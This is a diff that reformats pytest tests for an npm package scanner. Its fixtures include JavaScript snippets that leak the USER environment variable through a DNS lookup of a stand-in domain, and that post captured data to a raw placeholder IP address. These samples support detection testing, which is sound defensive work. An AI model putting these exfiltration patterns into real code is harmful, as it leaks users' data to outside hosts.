@@ -21,7 +21,10 @@ class Kit:
     def scan(tmp_path: Path, files: dict[str, str], name: str = "p-1.0.0.tgz") -> list:
         buffer = io.BytesIO()
         with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
-            for path, text in {"package.json": '{"name":"p","version":"1.0.0","main":"index.js"}', **files}.items():
+            for path, text in {
+                "package.json": '{"name":"p","version":"1.0.0","main":"index.js"}',
+                **files,
+            }.items():
                 data = text.encode()
                 info = tarfile.TarInfo("package/" + path)
                 info.size = len(data)
@@ -44,7 +47,9 @@ class TestDnsName:
         text = "const dns = require('dns');\ndns.resolve4(`${process.env.USER}.x.example.test`, () => {});\n"
         assert DNS_NAME in Kit.ids(Kit.scan(tmp_path, {"index.js": text}))
 
-    def test_a_lookup_of_a_fixed_name_beside_the_hostname_is_not_flagged(self, tmp_path: Path) -> None:
+    def test_a_lookup_of_a_fixed_name_beside_the_hostname_is_not_flagged(
+        self, tmp_path: Path
+    ) -> None:
         text = "const dns = require('dns');\nconst os = require('os');\nconst h = os.hostname();\ndns.lookup('example.org', () => {});\n"
         assert DNS_NAME not in Kit.ids(Kit.scan(tmp_path, {"index.js": text}))
 
@@ -54,7 +59,11 @@ class TestCaptureToRawIp:
     UPLOAD = "const axios = require('axios');\naxios.post('http://203.0.113.9:8080/u', { d: 1 });\n"
 
     def test_parts_split_across_two_files_of_one_package_block(self, tmp_path: Path) -> None:
-        found = [f for f in Kit.scan(tmp_path, {"index.js": self.CAPTURE, "utils/api.js": self.UPLOAD}) if f.rule_id == CAPTURE_IP]
+        found = [
+            f
+            for f in Kit.scan(tmp_path, {"index.js": self.CAPTURE, "utils/api.js": self.UPLOAD})
+            if f.rule_id == CAPTURE_IP
+        ]
         assert found
         assert found[0].severity >= Severity.HIGH
 
@@ -67,5 +76,9 @@ class TestCaptureToRawIp:
         assert CAPTURE_IP not in Kit.ids(first) | Kit.ids(second)
 
     def test_a_post_to_a_named_host_is_not_flagged(self, tmp_path: Path) -> None:
-        upload = "const axios = require('axios');\naxios.post('https://api.example.org/u', { d: 1 });\n"
-        assert CAPTURE_IP not in Kit.ids(Kit.scan(tmp_path, {"index.js": self.CAPTURE, "api.js": upload}))
+        upload = (
+            "const axios = require('axios');\naxios.post('https://api.example.org/u', { d: 1 });\n"
+        )
+        assert CAPTURE_IP not in Kit.ids(
+            Kit.scan(tmp_path, {"index.js": self.CAPTURE, "api.js": upload})
+        )
